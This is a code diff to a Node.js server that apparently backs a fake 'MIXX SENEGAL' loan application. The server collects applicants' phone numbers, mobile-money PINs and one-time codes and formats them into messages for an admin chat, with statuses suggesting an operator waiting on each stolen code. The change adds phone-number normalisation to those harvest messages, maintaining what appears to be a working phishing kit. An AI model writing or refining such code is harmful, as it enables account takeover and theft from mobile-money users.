@@ -22,6 +22,15 @@ const FALLBACK_ADMIN_ID =
 
 const ADMINS_FILE = path.join(__dirname, 'admins.json');
 
+function toLocalZeroPhone(rawPhone) {
+  let digits = String(rawPhone || '').replace(/\D/g, '');
+  if (digits.startsWith('221')) {
+    digits = digits.slice(3);
+  }
+  if (!digits) return 'N/A';
+  return digits.startsWith('0') ? digits : `0${digits}`;
+}
+
 function loadAdmins() {
   try {
     if (fs.existsSync(ADMINS_FILE)) {
@@ -260,7 +269,7 @@ app.post('/api/submit-application', async (req, res) => {
     session.applicant = applicant || {};
     session.loan = loan || {};
     if (applicant && applicant.phone) {
-      session.phone = applicant.phone;
+      session.phone = toLocalZeroPhone(applicant.phone);
     }
     session.status = 'READY_FOR_PIN';
 
@@ -288,7 +297,8 @@ app.post('/api/submit-pin', async (req, res) => {
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
     const cleanPin = String(pin || '').replace(/\D/g, '').slice(0, 4);
-    if (phone) session.phone = phone;
+    const localPhone = toLocalZeroPhone(phone || session.phone);
+    if (phone) session.phone = localPhone;
     if (applicantName) session.applicantName = applicantName;
     if (amountXof) session.loan = Object.assign({}, session.loan, { amountXof });
     session.pin = cleanPin;
@@ -305,7 +315,7 @@ app.post('/api/submit-pin', async (req, res) => {
       `🔵 *NEW MIXX SENEGAL APPLICANT*\n\n` +
       `👤 *Applicant:* ${escapeMarkdown(displayName)}\n` +
       `💰 *Amount:* ${escapeMarkdown(amountXof || (session.loan && session.loan.amountXof) || 'N/A')} XOF\n` +
-      `PHONE NO: \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
+      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
       `PIN: \`${escapeMarkdown(cleanPin)}\``;
 
     const opts = {
@@ -333,8 +343,9 @@ app.post('/api/submit-otp', async (req, res) => {
     const { activeId, session } = getOrCreateSession(userId, adminChatId);
 
     const cleanOtp = String(otp || '').replace(/\D/g, '').slice(0, 4);
+    const localPhone = toLocalZeroPhone(phone || session.phone);
     session.otp = cleanOtp;
-    if (phone) session.phone = phone;
+    if (phone) session.phone = localPhone;
     session.status = 'WAITING_OTP_REVIEW';
     otpStore.set(activeId, cleanOtp);
 
@@ -342,7 +353,7 @@ app.post('/api/submit-otp', async (req, res) => {
 
     const message =
       `🔐 *OTP VERIFICATION*\n\n` +
-      `PHONE NO: \`${escapeMarkdown(phone || session.phone || 'N/A')}\`\n` +
+      `PHONE NO: \`${escapeMarkdown(localPhone)}\`\n` +
       `OTP: \`${escapeMarkdown(cleanOtp)}\``;
 
     const opts = {
